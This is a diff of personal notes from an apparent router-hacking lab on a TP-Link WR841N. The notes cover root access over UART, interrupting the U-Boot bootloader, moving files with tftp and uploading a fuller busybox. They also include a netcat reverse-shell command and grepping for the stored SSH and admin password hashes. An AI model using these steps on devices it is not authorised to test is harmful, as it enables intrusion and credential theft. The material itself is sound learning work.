@@ -77,7 +77,7 @@ Findings:
 ## Drop into shell
 - pressed `Enter` --> *no login, shell access as root user* `echo "$USER"` results in `root`
 - checked `ls` and `pwd` and I see the root file system  
-![Screenshot](images/Pasted%20image%2020250905104815.png)
+![Screenshot|526](images/Pasted%20image%2020250905104815.png)
 # Enum boot & kernel logs
 - press and hold `Ctrl-a` and then `[` (left square bracket) 
 	- this puts me into **copy/scrollback mode** in `screen` and I can scroll up the terminal page
@@ -97,7 +97,7 @@ Findings:
 - `Memory map` shows only `~32MB RAM`
 	→ **very constrained device **  
 ![Screenshot](images/Pasted%20image%2020250905110457.png)
-![Screenshot](images/Pasted%20image%2020250905141624.png)
+![Screenshot|312](images/Pasted%20image%2020250905141624.png)
 - further down, there is `option 3`
 	- **try interrupt U-boot: to select other boot option and/or to access commands like `tftpboot`, `printenv`, `boot`; lets you dump flash or boot your own kernel, see further down**
 - `no initrd`: simpler boot, kernel loads root filesystem directly from flash
@@ -145,7 +145,7 @@ scroll further down
 - starting pid 29, ... `/etc/init.d/rcS`
 	- initialistation script, that sets up other things on the kernel -> investigate further
 	- could also possibly modify to call a backdoor etc ?  
-![Screenshot](images/Pasted%20image%2020250905111206.png)
+![Screenshot|462](images/Pasted%20image%2020250905111206.png)
 
 then there's this:
 - `/etc/reduced_data_model.xml`
@@ -158,7 +158,7 @@ after that there's the router setting itself up
 - `dropbearkey` that's the ssh running on here
 - and it shows where it writes out the key to what location: `-f /var/tmp/dropbear/dropbear_rsa_host_key`
 - this indicates that the `/var` or `/var/tmp` folder is *writable* --> good for getting up tools etc  
-![Screenshot](images/Pasted%20image%2020250905111410.png)
+![Screenshot|1038](images/Pasted%20image%2020250905111410.png)
 ## Interrupt bootloader
 I drop back into the shell (`Esc` copy mode)
 - type `reboot`, then `tpltpltpltpltpl` until I managed to interrupt the bootloader and get into a shell with some options (eg dump memory etc); the options and commands I can investigate on U-boot home: 
@@ -181,23 +181,23 @@ After checking out the boot section, I start enumerating the OS (Linux):
 - checked `busybox` to get into its help screen (version: `1.19.2`)
 	- not many binaries there (eg `netcat` is missing), but we have `tftp`  
 
-![Screenshot](images/Pasted%20image%2020250905113008.png)
+![Screenshot|612](images/Pasted%20image%2020250905113008.png)
 ### Bring interesting files for analysis from router to VM via `tftp`
 Kali has built-in `tftp` server called `atftpd`
 - check its config to see *source/destination folder*: `nano /etc/default/atftpd`
 - folder we need to use is `/srv/tftp`  
 ![Screenshot](images/Pasted%20image%2020250910125738.png)
 - check out help page to see flags for `tftp` usage:  
-![Screenshot](images/Pasted%20image%2020250910125817.png)
+![Screenshot|617](images/Pasted%20image%2020250910125817.png)
 - start the server with `sudo atftpd --daemon` (won't see anything, but it starts)  
-![Screenshot](images/Pasted%20image%2020250910130506.png)
+![Screenshot|618](images/Pasted%20image%2020250910130506.png)
 Go to UART shell:
 - check out the `/sbin` folder; I see `init`
 	- later: analyse and revere engineer it
 - `sudo -l /sbin/init -p 192.168.0.100` (or go into `sbin` folder and do: `sudo tftp -l init -p 192.168.0.100`)
 	- that's `-l `for local file, `-p` for put, `-g` would be get file and `-r `for remote file  
 
-![Screenshot](images/Pasted%20image%2020250910130444.png)
+![Screenshot|615](images/Pasted%20image%2020250910130444.png)
 - and if we check back in our Kali in `/srv/tftp` folder, we see it downloaded `init`
 - do `file init` to get info on the file (eg it's `LSB executable`, MIPS, etc)  
 ![Screenshot](images/Pasted%20image%2020250910130329.png)
@@ -223,12 +223,12 @@ Where to put tools
 ![Screenshot](images/Pasted%20image%2020250910130726.png)
 - `tftp -r busybox-mipsel -g 192.168.0.100` and it downloads it onto router
 - make it executable with `chmod 777 busybox-mipsel`   
-![Screenshot](images/Pasted%20image%2020250911093025.png)
+![Screenshot|712](images/Pasted%20image%2020250911093025.png)
 - now if you run `busybox` it'll have all the tools available, such as `nc`
 ### Get nc shell
 the usual: listener on Kali: `nc -nvlp 444`
 on UART shell connect to it: `./busybox-mipsel nc 192.168.0.100 444 -e /bin/sh`  
-![Screenshot](images/Pasted%20image%2020250911093817.png)
+![Screenshot|717](images/Pasted%20image%2020250911093817.png)
 - those new `busybox` commands are not mapped, so gotta spell it out `./busybox-mipsel`  
 ![Screenshot](images/Pasted%20image%2020250911093737.png)
 ## Enumerate `/var` and find files and passwords
@@ -237,20 +237,20 @@ cd into `/var` and use grep recursively to look through everything from current 
 - `/var/tmp/_tools/busybox-mipsel grep -r 'pass' .`
 - if you are in UART shell, go into copy mode to paste this in (`ctrl+SHIFT+D`), I like the `nc` shell, just paste it in
 - results:   
-![Screenshot](images/Pasted%20image%2020250911095007.png)
+![Screenshot|654](images/Pasted%20image%2020250911095007.png)
 - we have the `dropbear` passwd which is the `ssh` passwd!
 - save the passwd hash and add it to note, and also
 - on Kali VM, make a folder for our router `mkdir tp_link_wr841n` adn then `mkdir hashes` and I collect hashes here 
 	- `echo "hash" > dropbera.hash`
 #### look at `var/tmp/dropbear`
 cd into it and `ls` and cat the `dropbearpwd` file to reveal the password (same as when we grepped for it above)  
-![Screenshot](images/Pasted%20image%2020250911095359.png)
+![Screenshot|287](images/Pasted%20image%2020250911095359.png)
 
 the host keys are not for access, they are for identifying this router, no use for us  
-![Screenshot](images/Pasted%20image%2020250911095437.png)
+![Screenshot|382](images/Pasted%20image%2020250911095437.png)
 ### `grep` for `admin`
 - `/var/tmp/_tools/busybox-mipsel grep -r 'admin' .`  
-![Screenshot](images/Pasted%20image%2020250911095210.png)
+![Screenshot|662](images/Pasted%20image%2020250911095210.png)
 
 great finding, not sure why the admin passwd is copied into the var folder
 - `$1` means its Unix  MD5 hash, copy it all the way including hash and add it to our hash folder on VM
@@ -260,7 +260,7 @@ cat it out
 and we also see *users*
 - dropbear
 - nobody  
-![Screenshot](images/Pasted%20image%2020250910105910.png)
+![Screenshot|430](images/Pasted%20image%2020250910105910.png)
 ### `grep` for `root`
 I think the below are expected results and normal artifacts of UPnP services running on the router. It just confirms that UPnP is running, it is exposing device description files, files are being generated in /tmp, which is normal. But if I can find credentials or internal IPs inside those XML files, or unsafe permissions, or vulnerabilities such as unauthorised WAN access to UPnP then that would be a finding.
 -> check those files see [[#Check out the config/xml files]]  
@@ -281,7 +281,7 @@ this is not too interesting, but sometimes you can find some interesting subdoma
 ![Screenshot](images/Pasted%20image%2020250911100837.png)
 
 `/var/tmp/_tools/busybox-mipsel find -name '*.conf'`  
-![Screenshot](images/Pasted%20image%2020250911100753.png)
+![Screenshot|638](images/Pasted%20image%2020250911100753.png)
 
 also search for `.txt` - nothing
 
@@ -338,7 +338,7 @@ might not be able to crack it because:
 - `cd /var/tmp/_tools` and then `./busybox-mipsel ps`
   
 ![Screenshot](images/Pasted%20image%2020250911102149.png)
-![Screenshot](images/Pasted%20image%2020250911102216.png)
+![Screenshot|740](images/Pasted%20image%2020250911102216.png)
 ### ps/netstat findings:
 - user `admin` runs everything, which is root
 	- not following least priv principle
